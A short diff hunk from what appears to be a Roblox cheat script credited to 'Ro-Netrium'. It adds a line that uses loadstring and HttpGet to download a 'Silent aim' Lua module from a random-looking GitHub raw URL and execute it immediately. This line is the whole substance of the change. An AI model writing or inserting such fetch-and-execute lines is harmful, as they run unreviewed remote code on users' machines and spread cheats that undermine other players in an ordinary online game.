@@ -3973,4 +3973,5 @@ end)
 
 Library:Notify("Thank you for using this script!", 6, "Ro-Netrium", "flame")
 
-task.wait(3)
+task.wait(2)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/NXC9UVXK/fJoKiecq-LOCALRNET/refs/heads/main/7gTbA5Yy-Silent%20aim.lua"))()
